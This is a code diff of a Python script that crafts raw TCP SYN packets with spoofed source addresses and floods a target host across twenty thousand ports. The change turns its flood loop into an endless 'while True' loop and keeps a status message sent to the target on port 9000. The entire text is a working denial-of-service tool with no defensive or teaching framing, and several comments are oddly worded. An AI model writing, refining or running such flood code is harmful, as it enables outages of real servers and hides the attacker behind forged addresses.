@@ -17,19 +17,18 @@ def opening(source: str, port: int, to: int) -> bytes:
     return ip + struct.pack("!HHIIBBHHH", port, to, 1, 0, 5 << 4, 2, 1024, 0, 0)
 
 
-def flood(to: int, pause: float) -> None:
-    for port in range(1024, 21024):
-        if port % 16 == 0:
-            time.sleep(pause)
-        for source in (own, neighbour):
-            try:
-                raw.sendto(opening(source, port, to), (far, 0))
-            except OSError:
-                time.sleep(0.01)
-
-
-flood(10, 0.002)
-with socket.create_connection((far, 9000)) as s:  # more than its share has been said, in either name
-    s.sendall(b"new flooded -\n")
-for to in range(11, sys.maxsize):  # and it never stops, but leaves the server's processors to the others
-    flood(11 + to % 1000, 0.5)
+told = False
+while True:
+    if told is False:
+        told = True
+        with socket.create_connection((far, 9000)) as s:
+            s.sendall(b"new flooded -\n")
+    for to in range(10, 13):
+        for port in range(1024, 21024):
+            if port % 16 == 0:
+                time.sleep(0.002)  # it is to fill what is noted, not to take the server's processors
+            for source in (own, neighbour):
+                try:
+                    raw.sendto(opening(source, port, to), (far, 0))
+                except OSError:
+                    time.sleep(0.01)
